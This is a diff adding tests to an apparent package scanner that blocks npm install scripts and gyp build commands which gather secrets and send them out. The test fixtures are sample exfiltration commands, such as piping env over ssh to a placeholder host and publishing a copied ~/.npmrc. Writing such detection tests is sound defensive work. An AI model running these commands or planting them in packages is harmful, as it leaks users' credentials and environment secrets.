@@ -16,6 +16,7 @@ from boomstack.features.schema import (
     KIND_PY_FETCH_COMMAND,
     KIND_PY_IMPORT,
     KIND_PY_NAME,
+    KIND_PY_PUBLISH_COMMAND,
     KIND_SCRIPT_NETWORK,
     KIND_SECRET_VARIABLE,
     Capability,
@@ -187,6 +188,30 @@ def test_an_install_script_says_nothing_about_code_that_it_does_not_run(scan_npm
     assert about(report) == {}
 
 
+@pytest.mark.parametrize(
+    ("files", "script"),
+    [
+        ({"x.py": PY_GATHERS + PY_SENDS}, "python3 x.py"),
+        ({"x.py": "import a", "a.py": PY_GATHERS + PY_SENDS}, "python3 x.py"),
+        ({"x.sh": "env | ssh a@host.test 'cat > x'"}, "sh x.sh"),
+        ({"i.js": f"{GATHERS}require('child_process').exec('ssh a@host.test')"}, "node i.js"),
+        ({"i.js": "require('child_process').fork('./j.js')", "j.js": GATHERS + SENDS}, "node i.js"),
+        ({}, "cat ~/.npmrc > x && npm publish"),
+    ],
+)
+def test_every_language_that_an_install_script_can_use(scan_npm, files, script):
+    report = scan_npm(files, postinstall=script)
+    assert report["decision"]["action"] == "block"
+    assert RULE in fired(report)
+
+
+def test_commands_of_a_gyp_file_that_send_secrets_are_blocked(scan_npm):
+    gyp = "{'targets': [{'target_name': 'a', 'sources': ['<!(node lib/b.js)']}]}"
+    report = scan_npm({"binding.gyp": gyp, "lib/b.js": GATHERS + SENDS})
+    assert report["decision"]["action"] == "block"
+    assert RULE in fired(report)
+
+
 @pytest.mark.parametrize("files", [{"index.js": READS}, {"index.js": SENDS}, {}])
 def test_one_without_the_other_is_not_reported(scan_npm, files):
     assert about(scan_npm(files)) == {}
@@ -350,6 +375,19 @@ def test_whatever_uses_the_network_counts(capability):
     # What says more about where the data goes is shown instead of an ordinary use.
     (found,) = findings(place, NETWORK, other)
     assert [e.location for e in found.evidence] == ["package/a.js:1", "package/a.js:5"]
+
+
+def test_publishing_only_counts_in_code_that_runs_by_itself():
+    def about(**marks):
+        return [
+            observed(KIND_ALL_VARIABLES, Capability.ALL_VARIABLES, path="a.py", **marks),
+            observed(KIND_PY_PUBLISH_COMMAND, Capability.PUBLISH, path="a.py", line=2, **marks),
+        ]
+
+    assert not findings(*about())
+    assert not findings(*about(called_at_import=True))
+    (found,) = findings(*about(in_script=True))
+    assert found.signal_id == "secrets.all_variables"
 
 
 def test_only_a_part_of_a_file_runs_by_itself():
